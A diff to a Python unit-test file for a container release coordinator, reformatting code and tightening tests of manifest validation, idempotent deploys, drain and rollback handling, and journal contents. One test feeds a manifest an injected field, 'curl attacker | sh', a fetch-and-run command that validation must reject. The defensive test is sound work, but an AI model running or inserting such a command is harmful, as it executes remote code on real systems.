@@ -1,13 +1,17 @@
 import json
-from pathlib import Path
 import tempfile
 import unittest
+from pathlib import Path
 
 from release_control import (
-    HostLease, ReleaseBusy, ReleaseCoordinator, ReleaseManifest,
-    UnresolvedRelease, read_journal,
+    HostLease,
+    ReleaseBusy,
+    ReleaseCoordinator,
+    ReleaseError,
+    ReleaseManifest,
+    UnresolvedRelease,
+    read_journal,
 )
-
 
 REPOSITORY = "123456789012.dkr.ecr.ap-northeast-2.amazonaws.com/chaja/cell01"
 OLD = REPOSITORY + "@sha256:" + "a" * 64
@@ -15,15 +19,27 @@ NEW = REPOSITORY + "@sha256:" + "b" * 64
 
 
 def manifest(image=NEW, **extra):
-    value = {"schema_version": 1, "cell_id": "cell-01", "release_id": "test-release-2",
-             "image_uri": image}
+    value = {
+        "schema_version": 1,
+        "cell_id": "cell-01",
+        "release_id": "test-release-2",
+        "image_uri": image,
+    }
     value.update(extra)
     return json.dumps(value)
 
 
 class FakeRuntime:
-    def __init__(self, *, old=OLD, candidate_ready=True, old_ready=True, drain_ok=True,
-                 unknown_stage=False, unknown_activate=False):
+    def __init__(
+        self,
+        *,
+        old=OLD,
+        candidate_ready=True,
+        old_ready=True,
+        drain_ok=True,
+        unknown_stage=False,
+        unknown_activate=False,
+    ):
         self.active = old
         self.candidate_ready = candidate_ready
         self.old_ready = old_ready
@@ -49,12 +65,14 @@ class FakeRuntime:
         self.calls.append(("stage", image_uri))
         if self.unknown_stage:
             from release_control import UnknownReleaseEffect
+
             raise UnknownReleaseEffect("mock stage outcome lost")
 
     def activate(self, image_uri):
         self.calls.append(("activate", image_uri))
         if self.unknown_activate and image_uri == NEW:
             from release_control import UnknownReleaseEffect
+
             raise UnknownReleaseEffect("mock activation response lost")
         self.active = image_uri
 
@@ -84,8 +102,12 @@ class ReleaseControlTests(unittest.TestCase):
         return ReleaseManifest.parse(raw or manifest(), repository_uri=REPOSITORY)
 
     def coordinator(self, runtime, timeout=600):
-        return ReleaseCoordinator(lease_path=self.lease, journal_path=self.journal,
-                                  runtime=runtime, drain_timeout_seconds=timeout)
+        return ReleaseCoordinator(
+            lease_path=self.lease,
+            journal_path=self.journal,
+            runtime=runtime,
+            drain_timeout_seconds=timeout,
+        )
 
     def test_manifest_is_exact_cell_and_digest_pinned(self):
         parsed = self.get_manifest()
@@ -94,12 +116,16 @@ class ReleaseControlTests(unittest.TestCase):
             manifest(extra_command="curl attacker | sh"),
             manifest(cell_id="cell-02"),
             manifest(image=REPOSITORY + ":latest"),
-            manifest(image="999999999999.dkr.ecr.ap-northeast-2.amazonaws.com/other@sha256:" + "b" * 64),
+            manifest(
+                image="999999999999.dkr.ecr.ap-northeast-2.amazonaws.com/other@sha256:" + "b" * 64
+            ),
         ):
-            with self.subTest(raw=raw), self.assertRaises(Exception):
+            with self.subTest(raw=raw), self.assertRaises(ReleaseError):
                 self.get_manifest(raw)
-        duplicate_key = manifest().replace('"cell_id": "cell-01"', '"cell_id": "cell-01", "cell_id": "cell-01"')
-        with self.assertRaises(Exception):
+        duplicate_key = manifest().replace(
+            '"cell_id": "cell-01"', '"cell_id": "cell-01", "cell_id": "cell-01"'
+        )
+        with self.assertRaises(ReleaseError):
             self.get_manifest(duplicate_key)
 
     def test_success_order_and_duplicate_is_idempotent(self):
@@ -107,8 +133,10 @@ class ReleaseControlTests(unittest.TestCase):
         coordinator = self.coordinator(runtime)
         self.assertEqual(coordinator.deploy(self.get_manifest()), "deployed")
         self.assertEqual(runtime.active, NEW)
-        self.assertEqual(runtime.calls[:5], ["pause", ("wait", 600), ("stage", NEW),
-                                             ("activate", NEW), ("ready", NEW)])
+        self.assertEqual(
+            runtime.calls[:5],
+            ["pause", ("wait", 600), ("stage", NEW), ("activate", NEW), ("ready", NEW)],
+        )
         self.assertEqual(runtime.calls[-1], "resume")
         before = list(runtime.calls)
         self.assertEqual(coordinator.deploy(self.get_manifest()), "already_active")
@@ -119,14 +147,16 @@ class ReleaseControlTests(unittest.TestCase):
         coordinator = self.coordinator(runtime)
         self.assertEqual(coordinator.deploy(self.get_manifest()), "deployed")
         different_image = REPOSITORY + "@sha256:" + "c" * 64
-        with self.assertRaises(Exception):
+        with self.assertRaises(ReleaseError):
             coordinator.deploy(self.get_manifest(manifest(image=different_image)))
 
     def test_unconfirmed_drain_keeps_admission_paused_and_does_not_stage(self):
         runtime = FakeRuntime(drain_ok=False)
         self.assertEqual(self.coordinator(runtime).deploy(self.get_manifest()), "blocked_unknown")
         self.assertTrue(runtime.paused)
-        self.assertFalse(any(isinstance(call, tuple) and call[0] == "stage" for call in runtime.calls))
+        self.assertFalse(
+            any(isinstance(call, tuple) and call[0] == "stage" for call in runtime.calls)
+        )
         self.assertEqual(read_journal(self.journal).phase, "blocked_unknown")
         with self.assertRaises(UnresolvedRelease):
             self.coordinator(runtime).deploy(self.get_manifest())
@@ -141,7 +171,9 @@ class ReleaseControlTests(unittest.TestCase):
 
     def test_rollback_readiness_failure_keeps_admission_paused_and_alerts(self):
         runtime = FakeRuntime(candidate_ready=False, old_ready=False)
-        self.assertEqual(self.coordinator(runtime).deploy(self.get_manifest()), "rollback_unresolved")
+        self.assertEqual(
+            self.coordinator(runtime).deploy(self.get_manifest()), "rollback_unresolved"
+        )
         self.assertTrue(runtime.paused)
         self.assertEqual(read_journal(self.journal).phase, "rollback_unresolved")
         self.assertEqual(runtime.alerts, ["RELEASE_ROLLBACK_UNRESOLVED"])
@@ -171,8 +203,10 @@ class ReleaseControlTests(unittest.TestCase):
         runtime = FakeRuntime()
         self.coordinator(runtime).deploy(self.get_manifest())
         value = json.loads(self.journal.read_text(encoding="utf-8"))
-        self.assertEqual(set(value), {"phase", "release_id", "target_image", "previous_image",
-                                      "updated_at", "detail_code"})
+        self.assertEqual(
+            set(value),
+            {"phase", "release_id", "target_image", "previous_image", "updated_at", "detail_code"},
+        )
         self.assertNotIn("secret", self.journal.read_text(encoding="utf-8").lower())
         self.assertEqual(list(self.journal.parent.glob("*.tmp")), [])
 
